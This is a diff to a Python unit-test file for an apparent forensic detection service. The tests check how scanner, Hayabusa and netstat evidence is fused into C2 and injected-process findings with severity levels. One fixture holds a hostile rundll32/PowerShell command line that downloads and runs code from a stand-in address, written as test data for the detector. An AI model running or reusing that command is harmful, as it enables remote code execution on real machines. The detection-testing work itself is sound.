@@ -24,6 +24,7 @@ from services.fusion.schema import Entity, FusionGraph  # noqa: E402
 
 T0, T1 = "2026-05-01T08:00:00Z", "2026-05-01T08:30:00Z"
 NET = "Windows.Network.Netstat"
+HAY = "Windows.Hayabusa.Rules"
 
 
 def _graph(collected=None, memory=None, floor="medium"):
@@ -109,6 +110,29 @@ class FlaggedIndicator(unittest.TestCase):                         # N1, N6
         self.assertIsNone(keys.is_flagged_indicator(
             self._ioc(anomaly=40, artifact="DetectRaptor.Windows.Detection.Webhistory", kind="domain")))
 
+    def test_the_sources_that_name_an_address_set_the_flag(self):            # batch 6 item 11
+        from services.fusion.mappers.agentic import _thor_finding
+        from services.fusion.mappers.external import map_external
+
+        def flags(level, line=False):
+            if line:
+                import json
+                d = {"time": T0, "hostname": "h", "level": level, "module": "ProcessCheck",
+                     "message": "Malicious connection", "score": 90, "remote_ip": "203.0.113.50",
+                     "reason_1": "C2 address match", "log_version": "v1.0.0"}
+                self.assertEqual(["203.0.113.50"], _thor_finding(json.dumps(d))["ips"])
+                ents, _ = map_agentic({"Generic.Scanner.ThorZIP/ThorResultsJson": [
+                    {"Line": json.dumps(d), **_host(1)}]}, run_id="r")
+            else:
+                ents, _ = map_external({"External.edr": [{"n": {"ts": T0, "host": "PC1", "dst_ip": "203.0.113.50",
+                                                               "severity": level, "rule": "C2 beacon"}}]},
+                                       run_id="r", data_type="edr", label="x")
+            return [e.flags for e in ents if e.id == "ioc:ip:203.0.113.50"]
+        self.assertEqual([["detection"]], flags("high"))
+        self.assertEqual([[]], flags("medium"))
+        self.assertEqual([["detection"]], flags("Alert", line=True))
+        self.assertEqual([[]], flags("Warning", line=True))
+
     def test_rarity_counts_only_in_a_large_fleet(self):
         self.assertTrue(keys.is_flagged_indicator(self._ioc(), 1, 69))
         self.assertIsNone(keys.is_flagged_indicator(self._ioc(), 1, 7))          # every address is rare there
@@ -167,12 +191,68 @@ class InjectionTiers(unittest.TestCase):                          # P1-P5, P8, N
                                    laddr="0.0.0.0"))
         return data
 
-    def test_pe_image_and_a_rare_address_on_a_live_socket_is_c2(self):
-        (f,) = _about(_fuse(self._rundll()), 3300)
+    def _named(self, level="high", raddr="198.51.100.9"):
+        """A Hayabusa rule at `level` naming the address (batch 6 item 11)."""
+        return [{"Title": "Network Connection To A Known Bad Address", "Level": level, "Channel": "Sysmon",
+                 "EID": 3, "Computer": "PC1", "Timestamp": T1, "RecordID": 9,
+                 "Details": f"Proc: C:\\Windows\\System32\\rundll32.exe ¦ TgtIP: {raddr} ¦ TgtPort: 443",
+                 **_host(1)}]
+
+    def test_pe_image_and_a_named_address_on_a_live_socket_is_c2(self):
+        d = self._rundll()
+        d[HAY] = self._named()
+        (f,) = _about(_fuse(d), 3300)
         self.assertEqual(("critical", "Injected process with C2 — rundll32.exe (3300) on PC1"), (f.severity, f.title))
         self.assertIn("T1071", f.mitre)
-        self.assertIn("contacted from only 1 of the 10 hosts", f.summary)
+        self.assertIn("198.51.100.9 (a detection)", f.summary)
         self.assertNotIn("beaconing", f.summary)
+
+    def test_a_merely_rare_address_is_an_unusual_connection_not_c2(self):     # batch 6 item 3
+        (f,) = _about(_fuse(self._rundll()), 3300)
+        self.assertEqual(("high", "rundll32.exe (3300) with injected memory has an unusual connection to "
+                                  "198.51.100.9 on PC1"), (f.severity, f.title))
+        self.assertIn("contacted from only 1 of the 10 hosts", f.summary)
+        d = self._rundll()
+        d[HAY] = self._named(level="medium")         # a medium rule naming it is no verdict
+        self.assertEqual(["high"], [f.severity for f in _about(_fuse(d), 3300)])
+
+    def test_a_generic_rule_is_no_family_and_metadata_is(self):                 # batch 6 item 3
+        d = self._rundll()
+        d[HAY] = self._named()
+        d["Windows.Detection.Malfind"] = [_malfind(3300, "rundll32.exe", "suspicious")]   # no MZ
+        (f,) = _about(_fuse(d), 3300)
+        self.assertEqual("high", f.severity)
+        self.assertNotIn("C2", f.title)
+        d["Windows.Detection.Malfind"][0]["YaraHit"] = [{"Rule": "mem_rule_x", "Meta": {"malware_family": "FamX"}}]
+        self.assertEqual(["critical"], [f.severity for f in _about(_fuse(d), 3300)])
+
+    def test_rx_memory_and_a_lookalike_region_are_not_a_runtime(self):          # batch 6 item 4
+        d = {"Windows.System.Pslist": [_proc(3300, "rundll32.exe", r"C:\Windows\System32\rundll32.exe")],
+             "Windows.Detection.Malfind": [_malfind(3300, "rundll32.exe", "shellcode_get_eip", prot="xr")],
+             NET: [_sock(3300, "rundll32.exe", "198.51.100.9")]}
+        (f,) = _about(_fuse(d), 3300)
+        self.assertEqual("high", f.severity)
+        self.assertIn("with injected memory connects to", f.title)
+        # The same stager in Excel and rundll32: one injector, not Excel's runtime.
+        d = {"Windows.System.Pslist": [_proc(2040, "EXCEL.EXE", r"C:\Program Files\Office\EXCEL.EXE"),
+                                       _proc(3300, "rundll32.exe", r"C:\Windows\System32\rundll32.exe")],
+             "Windows.Detection.Malfind": [_malfind(2040, "EXCEL.EXE", "shellcode_get_eip"),
+                                           _malfind(3300, "rundll32.exe", "shellcode_get_eip")]}
+        self.assertEqual(["high"], [f.severity for f in _about(_fuse(d), 3300)])
+        self.assertEqual(["medium"], [f.severity for f in _about(_fuse(d), 2040)])
+
+    def test_a_script_host_with_a_rare_live_connection_is_high(self):          # batch 6 item 4
+        ps = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+        d = {"Windows.System.Pslist": [_proc(3300, "powershell.exe", ps)] + _fleet(10),
+             "Windows.Detection.Malfind": [_malfind(3300, "powershell.exe", "shellcode_get_eip")],
+             NET: [_sock(3300, "powershell.exe", "198.51.100.9")]}
+        (f,) = _about(_fuse(d), 3300)
+        self.assertEqual("high", f.severity)
+        self.assertIn("connects to 198.51.100.9", f.title)
+        d["Windows.System.Pslist"] = d["Windows.System.Pslist"][:1]          # a small case: nothing is rare
+        (f,) = _about(_fuse(d), 3300)
+        self.assertEqual("medium", f.severity)
+        self.assertTrue(f.lowered_by)                 # a counterweight: kept past any floor
 
     def test_the_same_in_a_small_case_is_high_not_c2(self):
         (f,) = _about(_fuse(self._rundll(fleet=1)), 3300)
@@ -188,7 +268,7 @@ class InjectionTiers(unittest.TestCase):                          # P1-P5, P8, N
 
     def test_netstat_listed_before_pslist_still_links(self):                    # P15
         d = self._rundll()
-        d = {NET: d[NET], "Windows.Detection.Malfind": d["Windows.Detection.Malfind"],
+        d = {NET: d[NET], HAY: self._named(), "Windows.Detection.Malfind": d["Windows.Detection.Malfind"],
              "Windows.System.Pslist": d["Windows.System.Pslist"]}
         self.assertEqual(["critical"], [f.severity for f in _about(_fuse(d), 3300)])
 
@@ -314,8 +394,28 @@ class LolbinConnection(unittest.TestCase):                        # M8 (identity
         self.assertIn("flagged", f.summary)
 
     def test_the_same_program_and_address_on_three_hosts_is_low(self):
-        fs = [f for f in _fuse(self._data(hosts=(1, 2, 3)), floor="low") if "holds an outbound" in f.title]
-        self.assertEqual({"low"}, {f.severity for f in fs})
+        # lowered, so still there at a new case's medium floor (batch 6 item 2)
+        fs = [f for f in _fuse(self._data(hosts=(1, 2, 3))) if "holds an outbound" in f.title]
+        self.assertEqual(3, len(fs))
+        self.assertEqual({("low", "common-destination")}, {(f.severity, f.lowered_by["rule"]) for f in fs})
+
+    def test_a_named_destination_is_judged_on_its_own(self):                    # batch 6 item 2
+        d = self._data(hosts=(1, 2, 3))
+        d[NET].append(_sock(4100, "rundll32.exe", "203.0.113.66", lport=50001))
+        d[HAY] = [{"Title": "Connection To A Known Bad Address", "Level": "high", "Channel": "Sysmon", "EID": 3,
+                   "Computer": "PC1", "Timestamp": T1, "RecordID": 5,
+                   "Details": "Proc: C:\\Windows\\System32\\rundll32.exe ¦ TgtIP: 203.0.113.66", **_host(1)}]
+        (f,) = [f for f in _fuse(d) if f.title.startswith("rundll32.exe holds an outbound") and "PC1" in f.title]
+        self.assertEqual("high", f.severity)
+        self.assertIn("to 203.0.113.66", f.title)
+        self.assertIn("flagged (a detection)", f.summary)
+        # a command that downloads and runs code also outweighs prevalence
+        d = self._data(hosts=(1, 2, 3))
+        d["Windows.System.Pslist"][0]["CommandLine"] = (
+            "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\";"
+            "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/a')")
+        (f,) = [f for f in _fuse(d) if f.title.startswith("rundll32.exe holds an outbound") and "PC1" in f.title]
+        self.assertEqual("high", f.severity)
 
     def test_a_closed_socket_or_an_ordinary_program_is_quiet(self):
         self.assertFalse([f for f in _fuse(self._data(status="TIME_WAIT")) if "holds an outbound" in f.title])
@@ -338,8 +438,9 @@ class ListeningFromUserFolder(unittest.TestCase):                 # M10 (identit
         self.assertEqual("high", f.severity)
 
     def test_loopback_only_is_low_and_program_files_is_quiet(self):
-        (f,) = self._rows(self._data(r"C:\Users\a\AppData\Local\x\agent.exe", laddr="127.0.0.1"), "low")
+        (f,) = self._rows(self._data(r"C:\Users\a\AppData\Local\x\agent.exe", laddr="127.0.0.1"))
         self.assertEqual("low", f.severity)
+        self.assertTrue(f.lowered_by)                 # kept past the medium floor (batch 6 item 2)
         self.assertEqual([], self._rows(self._data(r"C:\Program Files\Vendor\agent.exe"), "low"))
 
     def test_a_memory_listener_is_judged_by_its_command_line(self):
